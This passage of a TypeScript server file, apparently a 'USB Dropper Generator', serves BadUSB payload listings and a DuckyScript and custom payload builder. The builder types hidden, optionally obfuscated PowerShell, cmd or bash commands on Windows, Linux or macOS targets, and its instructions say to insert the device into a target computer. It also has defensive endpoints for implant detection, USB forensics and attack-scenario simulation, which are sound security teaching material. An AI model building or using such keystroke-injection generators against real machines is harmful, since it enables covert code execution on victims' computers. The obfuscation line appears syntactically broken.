+   668→   668→      if (category) results = results.filter(p => p.category === category);
+   669→   669→      if (os) results = results.filter(p => p.targetOS.includes(os));
+   670→   670→
+   671→   671→      return middleware.createResponse({
+   672→   672→        total: results.length,
+   673→   673→        categories: [...new Set(BADUSB_PAYLOADS.map(p => p.category))],
+   674→   674→        platforms: [...new Set(BADUSB_PAYLOADS.flatMap(p => p.targetOS))],
+   675→   675→        payloads: results.map(p => ({
+   676→   676→          id: p.id,
+   677→   677→          name: p.name,
+   678→   678→          category: p.category,
+   679→   679→          targetOS: p.targetOS,
+   680→   680→          detectionDifficulty: p.detectionDifficulty,
+   681→   681→          description: p.description
+   682→   682→        }))
+   683→   683→      }, request);
+   684→   684→    }
+   685→   685→
+   686→   686→    // Get Specific Payload
+   687→   687→    if (path.startsWith('/api/payloads/') && request.method === 'GET') {
+   688→   688→      const payloadId = path.split('/').pop();
+   689→   689→      const payload = BADUSB_PAYLOADS.find(p => p.id === payloadId);
+   690→   690→
+   691→   691→      if (!payload) {
+   692→   692→        return middleware.createResponse({ error: 'Payload not found' }, request, { status: 404 });
+   693→   693→      }
+   694→   694→
+   695→   695→      return middleware.createResponse(payload, request);
+   696→   696→    }
+   697→   697→
+   698→   698→    // DuckyScript Generator
+   699→   699→    if (path === '/api/generate/ducky' && request.method === 'POST') {
+   700→   700→      const body = await request.json() as DuckyScriptOptions;
+   701→   701→      const result = generateDuckyScript(body);
+   702→   702→
+   703→   703→      return middleware.createResponse({
+   704→   704→        ...result,
+   705→   705→        downloadFilename: 'payload.txt',
+   706→   706→        instructions: [
+   707→   707→          'Save this script to your USB Rubber Ducky or Flipper Zero',
+   708→   708→          'Insert device into target computer',
+   709→   709→          'Device will automatically type the payload',
+   710→   710→          'Test in isolated VM first!'
+   711→   711→        ],
+   712→   712→        warnings: [
+   713→   713→          'This payload simulates real attack techniques',
+   714→   714→          'Only use on systems you own or have explicit authorization',
+   715→   715→          'Some payloads may trigger antivirus/EDR solutions'
+   716→   716→        ]
+   717→   717→      }, request);
+   718→   718→    }
+   719→   719→
+   720→   720→    // Custom Payload Builder
+   721→   721→    if (path === '/api/generate/custom' && request.method === 'POST') {
+   722→   722→      const body = await request.json() as {
+   723→   723→        type: 'powershell' | 'cmd' | 'bash' | 'python';
+   724→   724→        code: string;
+   725→   725→        platform: 'windows' | 'linux' | 'macos';
+   726→   726→        obfuscate?: boolean;
+   727→   727→        addDelay?: boolean;
+   728→   728→      };
+   729→   729→
+   730→   730→      const duckyCommands = buildCustomPayload(body.type, body.code, body.platform, body.obfuscate, body.addDelay);
+   731→   731→      const generated = generateDuckyScript({ commands: duckyCommands, platform: body.platform });
+   732→   732→
+   733→   733→      return middleware.createResponse(generated, request);
+   734→   734→    }
+   735→   735→
+   736→   736→    // USB Descriptor Analysis
+   737→   737→    if (path === '/api/usb/analyze' && request.method === 'POST') {
+   738→   738→      const body = await request.json() as { hexData: string };
+   739→   739→      const result = parseUSBDescriptor(body.hexData);
+   740→   740→
+   741→   741→      return middleware.createResponse(result, request);
+   742→   742→    }
+   743→   743→
+   744→   744→    // USB Class Reference
+   745→   745→    if (path === '/api/usb/classes') {
+   746→   746→      return middleware.createResponse({ classes: USB_DEVICE_CLASSES }, request);
+   747→   747→    }
+   748→   748→
+   749→   749→    // Autorun Methods Reference
+   750→   750→    if (path === '/api/autorun') {
+   751→   751→      const os = url.searchParams.get('os');
+   752→   752→
+   753→   753→      let results = AUTORUN_METHODS;
+   754→   754→      if (os) results = results.filter(m => m.os.toLowerCase().includes(os.toLowerCase()));
+   755→   755→
+   756→   756→      return middleware.createResponse({
+   757→   757→        methods: results,
+   758→   758→        summary: {
+   759→   759→          total: results.length,
+   760→   760→          stillWorking: results.filter(m => m.stillWorks).length,
+   761→   761→          patched: results.filter(m => !m.stillWorks).length
+   762→   762→        }
+   763→   763→      }, request);
+   764→   764→    }
+   765→   765→
+   766→   766→    // Hardware Implant Detection Guide
+   767→   767→    if (path === '/api/implants') {
+   768→   768→      return middleware.createResponse({
+   769→   769→        indicators: IMPLANT_INDICATORS,
+   770→   770→        detectionChecklist: [
+   771→   771→          'Visually inspect all unfamiliar USB devices before use',
+   772→   772→          'Compare weight against known-good samples',
+   773→   773→          'Check device VID/PID against manufacturer database',
+   774→   774→          'Monitor for unexpected HID device appearances',
+   775→   775→          'Use USB data blocker for charging-only cables',
+   776→   776→          'Implement port-level USB access controls',
+   777→   777→          'Train staff to recognize social engineering involving USB devices'
+   778→   778→        ]
+   779→   779→      }, request);
+   780→   780→    }
+   781→   781→
+   782→   782→    // Forensics Artifacts
+   783→   783→    if (path === '/api/forensics') {
+   784→   784→      return middleware.createResponse({
+   785→   785→        artifacts: USB_FORENSICS_ARTIFACTS,
+   786→   786→        collectionOrder: [
+   787→   787→          '1. Capture live USB device state (lsusb, USBDeview)',
+   788→   788→          '2. Collect event logs for USB activity',
+   789→   789→          '3. Extract registry USBSTOR keys',
+   790→   790→          '4. Analyze SetupAPI logs',
+   791→   791→          '5. Check mount point history',
+   792→   792→          '6. Correlate timestamps with other security events'
+   793→   793→        ],
+   794→   794→        recommendedTools: [
+   795→   795→          'USBDeview (NirSoft) - Windows USB history',
+   796→   796→          'ForensicUSB - Deep USB forensics',
+   797→   797→          'Volatility - Memory forensics for USB devices',
+   798→   798→          'Autopsy - Full digital forensics suite',
+   799→   799→          'RECmd - Registry forensics'
+   800→   800→        ]
+   801→   801→      }, request);
+   802→   802→    }
+   803→   803→
+   804→   804→    // Simulation Mode
+   805→   805→    if (path === '/api/simulate' && request.method === 'POST') {
+   806→   806→      const body = await request.json() as {
+   807→   807→        scenario: 'corporate_drop' | 'mailing' | 'conference' | 'supply_chain';
+   808→   808→        environment: 'windows' | 'linux' | 'mixed';
+   809→   809→        securityControls: string[];
+   810→   810→      };
+   811→   811→
+   812→   812→      const simulationResult = runSimulation(body.scenario, body.environment, body.securityControls);
+   813→   813→      return middleware.createResponse(simulationResult, request);
+   814→   814→    }
+   815→   815→
+   816→   816→    return middleware.createResponse({ error: 'Endpoint not found' }, request, { status: 404 });
+   817→   817→
+   818→   818→  } catch (error) {
+   819→   819→    logger.error('Request processing failed', error instanceof Error ? error : new Error(String(error)));
+   820→   820→    const errResp = middleware.errorHandler(error, request);
+   821→   821→    return new Response(JSON.stringify(errResp.body), {
+   822→   822→      status: errResp.status,
+   823→   823→      headers: errResp.headers
+   824→   824→    });
+   825→   825→  }
+   826→   826→}
+   827→   827→
+   828→   828→/**
+   829→   829→ * Build custom payload commands from code input
+   830→   830→ */
+   831→   831→function buildCustomPayload(
+   832→   832→  type: string,
+   833→   833→  code: string,
+   834→   834→  platform: string,
+   835→   835→  obfuscate?: boolean,
+   836→   836→  addDelay?: boolean
+   837→   837→): string[] {
+   838→   838→  const commands: string[] = [];
+   839→   839→
+   840→   840→  // Initial delay for OS recognition
+   841→   841→  commands.push('DELAY 1000');
+   842→   842→
+   843→   843→  switch (platform) {
+   844→   844→    case 'windows':
+   845→   845→      // Open run dialog
+   846→   846→      commands.push('GUI r');
+   847→   847→      commands.push('DELAY 500');
+   848→   848→      
+   849→   849→      if (type === 'powershell') {
+   850→   850→        commands.push('STRING powershell -WindowStyle Hidden -Command "');
+   851→   851→        commands.push(obfuscate ? 'STRING [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String(''' : '');
+   852→   852→        // Add base64 encoded version if obfuscating
+   853→   853→        commands.push(`STRING ${code}"`);
+   854→   854→      } else if (type === 'cmd') {
+   855→   855→        commands.push('STRING cmd /c "');
+   856→   856→        commands.push(`STRING ${code}"`);
+   857→   857→      }
+   858→   858→      break;
+   859→   859→
+   860→   860→    case 'linux':
+   861→   861→      // Open terminal
+   862→   862→      commands.push('CTRL t'); // Most distros open terminal with Ctrl+Alt+T
+   863→   863→      commands.push('DELAY 800');
+   864→   864→      
+   865→   865→      if (type === 'bash') {
+   866→   866→        commands.push(`STRING ${code}`);
+   867→   867→      }
+   868→   868→      break;
+   869→   869→
+   870→   870→    case 'macos':
+   871→   871→      // Spotlight open
+   872→   872→      commands.push('GUI SPACE');
+   873→   873→      commands.push('DELAY 500');
+   874→   874→      commands.push('STRING Terminal');
+   875→   875→      commands.push('ENTER');
+   876→   876→      commands.push('DELAY 1000');
+   877→   877→      commands.push(`STRING ${code}`);
+   878→   878→      break;
+   879→   879→  }
+   880→   880→
+   881→   881→  // Execute
+   882→   882→  commands.push('ENTER');
+   883→   883→
+   884→   884→  // Cleanup
+   885→   885→  if (addDelay) {
+   886→   886→    commands.push('DELAY 500');
+   887→   887→    commands.push('STRING exit');
+   888→   888→    commands.push('ENTER');
+   889→   889→  }
+   890→   890→
+   891→   891→  return commands;
+   892→   892→}
+   893→   893→
+   894→   894→/**
+   895→   895→ * Run attack scenario simulation
+   896→   896→ */
+   897→   897→function runSimulation(
+   898→   898→  scenario: string,
+   899→   899→  environment: string,
+   900→   900→  securityControls: string[]
+   901→   901→): {
+   902→   902→  scenario: string;
+   903→   903→  successProbability: number;
+   904→   904→  timeline: Array<{ time: string; event: string; detected: boolean }>;
+   905→   905→  recommendations: string[];
+   906→   906→} {
+   907→   907→  const hasEDR = securityControls.includes('edr');
+   908→   908→  const hasApplicationWhitelisting = securityControls.includes('app_whitelisting');
+   909→   909→  const hasUSBBlocking = securityControls.includes('usb_blocking');
+   910→   910→  const hasUserTraining = securityControls.includes('user_training');
+   911→   911→
+   912→   912→  let successProbability = 80; // Base probability
+   913→   913→
+   914→   914→  const timeline: Array<{ time: string; event: string; detected: boolean }> = [];
+   915→   915→
+   916→   916→  switch (scenario) {
+   917→   917→    case 'corporate_drop':
+   918→   918→      timeline.push(
+   919→   919→        { time: '0:00', event: 'Attacker drops infected USB in parking lot/lobby', detected: false },
+   920→   920→        { time: 'Variable', event: 'Employee finds USB, curious about contents', detected: hasUserTraining ? true : false },
+   921→   921→        { time: '+30s', event: 'Employee inserts USB into workstation', detected: hasUSBBlocking ? true : false },
+   922→   922→        { time: '+35s', event: 'USB enumerates as HID keyboard', detected: hasEDR ? true : false },
+   923→   923→        { time: '+36s', event: 'Payload begins executing', detected: hasApplicationWhitelisting ? true : false },
+   924→   924→        { time: '+45s', event: 'Payload completes (if not blocked)', detected: false }
+   925→   925→      );
+   926→   926→      break;
+   927→   927→
+   928→   928→    case 'mailing':
+   929→   929→      timeline.push(
+   930→   930→        { time: '-1 day', event: 'Attacker mails USB to target organization', detected: false },
+   931→   931→        { time: '0:00', event: 'Reception receives package, routes to recipient', detected: false },
+   932→   932→        { time: '+2 hours', event: 'Recipient opens package, finds USB with "payroll" label', detected: hasUserTraining ? true : false },
+   933→   933→        { time: '+2h:05s', event: 'Recipient inserts USB to view contents', detected: hasUSBBlocking ? true : false },
+   934→   934→        { time: '+2h:06s', event: 'Attack executes', detected: hasEDR ? true : false }
+   935→   935→      );
+   936→   936→      break;
+   937→   937→
+   938→   938→    case 'conference':
+   939→   939→      timeline.push(
+   940→   940→        { time: '0:00', event: 'Attacker distributes "branded" USBs at conference booth', detected: false },
+   941→   941→        { time: '+1 hour', event: 'Attendee receives USB, assumes it\'s conference swag', detected: hasUserTraining ? true : false },
+   942→   942→        { time: '+4 hours', event: 'Attendee plugs into laptop to copy presentation files', detected: hasUSBBlocking ? true : false },
+   943→   943→        { time: '+4h:01s', event: 'Attack launches in background', detected: hasEDR ? true : false }
+   944→   944→      );
+   945→   945→      break;
+   946→   946→
+   947→   947→    case 'supply_chain':
+   948→   948→      timeline.push(
+   949→   949→        { time: '-2 weeks', event: 'Attacker compromises supplier or intercepts shipment', detected: false },
+   950→   950→        { time: '-1 week', event: 'Compromised USB device inserted into product packaging', detected: false },
+   951→   951→        { time: '0:00', event: 'Organization receives and deploys equipment', detected: false },
+   952→   952→        { time: '+1 day', event: 'Employee uses equipment, USB connects to internal network', detected: hasEDR ? true : false },
+   953→   953→        { time: '+1 day:01s', event: 'Implant establishes persistent access', detected: hasApplicationWhitelisting ? true : false }
+   954→   954→      );
+   955→   955→      break;
+   956→   956→  }
+   957→   957→
+   958→   958→  // Adjust probability based on controls
+   959→   959→  if (hasUSBBlocking) successProbability -= 60;
+   960→   960→  if (hasEDR) successProbability -= 20;
+   961→   961→  if (hasApplicationWhitelisting) successProbability -= 25;
+   962→   962→  if (hasUserTraining) successProbability -= 15;
+   963→   963→
+   964→   964→  successProbability = Math.max(5, Math.min(95, successProbability));
+   965→   965→
+   966→   966→  return {
+   967→   967→    scenario,
+   968→   968→    successProbability,
+   969→   969→    timeline,
+   970→   970→    recommendations: [
+   971→   971→      ...(!hasUSBBlocking ? ['Implement USB device allowlisting/blocking'] : []),
+   972→   972→      ...(!hasEDR ? ['Deploy endpoint detection and response solution'] : []),
+   973→   973→      ...(!hasApplicationWhitelisting ? ['Consider application control policies'] : []),
+   974→   974→      ...(!hasUserTraining ? ['Conduct security awareness training about USB risks'] : []),
+   975→   975→      'Implement principle of least privilege',
+   976→   976→      'Consider physical USB ports locks for sensitive workstations',
+   977→   977→      'Monitor for unauthorized USB device connections'
+   978→   978→    ].filter(Boolean) as string[]
+   979→   979→  };
+   980→   980→}
+   981→   981→
+   982→   982→// ============================================================================
+   983→   983→// SERVER STARTUP
+   984→   984→// ============================================================================
+   985→   985→
+   986→   986→logger.info(`Starting USB Dropper Generator on port ${PORT}`);
+   987→   987→
+   988→   988→const server = serve({
+   989→   989→  port: PORT,
+   990→   990→  fetch: handleRequest
+   991→   991→});
+   992→   992→
+   993→   993→logger.info(`USB Dropper Generator started successfully on http://localhost:${PORT}`);
+   994→   994→console.log(`💾 USB Security Tool running on http://localhost:${PORT}`);
+   995→   995→
